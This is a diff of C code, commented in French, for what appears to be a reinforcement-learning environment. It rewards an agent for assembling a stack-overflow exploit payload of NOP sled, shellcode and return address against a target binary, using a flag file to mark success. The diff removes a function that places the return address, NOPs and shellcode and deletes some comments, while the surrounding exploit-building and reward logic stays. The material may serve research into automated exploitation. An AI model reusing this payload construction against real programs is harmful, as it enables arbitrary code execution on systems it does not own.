@@ -47,7 +47,6 @@ int initExploitContext(ExploitContext *ctx, const char *binaryPath) {
             close(devNull);
         }
 
-        // Référence de 80 octets pour stabiliser BUFFER_ADDR sur la pile
         char dummyArg[81];
         memset(dummyArg, 'A', 80);
         dummyArg[80] = '\0';
@@ -130,27 +129,6 @@ void putRetAddr(void *args) {
     if (ctx->verbose) printf("[Action] Ecriture RetAddr 0x%x (len = %zu)\n", target, ctx->len);
 }
 
-void putShellcodeAfter(void *args) {
-    ExploitContext *ctx = (ExploitContext *)args;
-    size_t addedLen = 4 + 32 + SHELLCODE_LEN;
-    if (ctx->shellcodePlaced || ctx->len + addedLen >= sizeof(ctx->payload)) return;
-
-    int delta = (int)(ctx->len + addedLen) - 80;
-    uint32_t target = (uint32_t)((ctx->bufferAddr - delta) + ctx->len + 4 + 16);
-
-    memcpy(ctx->payload + ctx->len, &target, 4);
-    ctx->len += 4;
-
-    memset(ctx->payload + ctx->len, 0x90, 32);
-    ctx->len += 32;
-
-    memcpy(ctx->payload + ctx->len, SHELLCODE, SHELLCODE_LEN);
-    ctx->len += SHELLCODE_LEN;
-    ctx->shellcodePlaced = true;
-    ctx->retPlaced = true;
-    if (ctx->verbose) printf("[Action] RetAddr (0x%x) + 32 NOPs + Shellcode APRES (len = %zu)\n", target, ctx->len);
-}
-
 /* Exécution du binaire cible via argv[1] */
 int runTargetBinary(ExploitContext *ctx) {
     const char *flagFile = "/dev/shm/pwned_ok";
@@ -214,17 +192,15 @@ int exploitStep(int state, int action, float *reward, void *envContext) {
         return state;
     }
 
-    // Tant que shellcodePlaced == false : on ne peut mettre que des NOPs (0, 1) ou le Shellcode (2)
     if (!ctx->shellcodePlaced && action == 3) {
         *reward = -2.0f;
         return state;
     }
-    // Une fois shellcodePlaced == true : on ne peut plus mettre de NOPs ni de 2e Shellcode, uniquement RetAddr (3)
+
     if (ctx->shellcodePlaced && action != 3) {
         *reward = -2.0f;
         return state;
     }
-    // Une seule RetAddr autorisée
     if (ctx->retPlaced && action == 3) {
         *reward = -2.0f;
         return state;
@@ -251,7 +227,6 @@ int exploitStep(int state, int action, float *reward, void *envContext) {
     }
 
     if (res == 1) {
-        // Crash = il est allé trop loin ou a sauté au mauvais endroit
         *reward = -1.0f;
         return block + (ctx->shellcodePlaced ? OFFSET_SC : 0) + (ctx->retPlaced ? OFFSET_RET : 0);
     }
